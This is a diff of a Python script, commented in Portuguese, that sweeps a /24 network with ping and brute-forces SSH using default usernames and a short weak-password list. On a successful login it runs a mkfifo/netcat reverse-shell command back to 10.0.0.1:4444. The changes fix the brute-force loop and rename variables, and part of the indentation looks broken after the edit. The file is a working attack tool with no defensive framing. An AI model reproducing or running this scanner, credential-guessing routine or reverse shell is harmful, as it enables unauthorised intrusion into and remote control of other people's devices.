@@ -1,12 +1,10 @@
-import socket
-import threading
 import paramiko
 from datetime import datetime
 from icmplib import ping
 #from router_login import usernames, passwords - não vamo usar isso por enquanto
 
 # realiza o brute force SSH em um host específico
-def ssh_brute_force(host, username, password):
+def ssh_brute_force(host, username, passwordList):
     for password in passwordList:
         try:
             client = paramiko.SSHClient()
@@ -22,23 +20,24 @@ def ssh_brute_force(host, username, password):
 
             comandoReverse = "mkfifo /tmp/f; cat /tmp/f | bash -i 2>&1 | nc 10.0.0.1 4444 > /tmp/f"
             stdin, stdout, stderr = client.exec_command(comandoReverse)
+            
+            client.close()
             return host, password
         except paramiko.AuthenticationException:
             print(f"Falha na autenticação SSH. Usuário: {username}, Senha: {password}")
             continue
-        return None, None
+    return None, None
 
 def scanNetwork(network):
     faixaIP = [network + "." + str(i) for i in range(1, 255)]
     username = ["admin", "root", "user"]
-    wordList = ["admin", "password", "123456", "root", "toor", "guest"]
+    passwordList = ["admin", "password", "123456", "root", "toor", "guest"]
 
     for ip in faixaIP:
         if ping(ip, count=1, timeout=1).is_alive:
             print(f"Dispositivo ativo encontrado: {ip}")
             for user in username:
-                for password in wordList:
-                    host, senha = ssh_brute_force(ip, user, password)
+                    host, senha = ssh_brute_force(ip, user, passwordList)
                     if host and senha:
                         print(f"Dispositivo vulnerável encontrado! IP: {host}, Senha: {senha}")
                         break
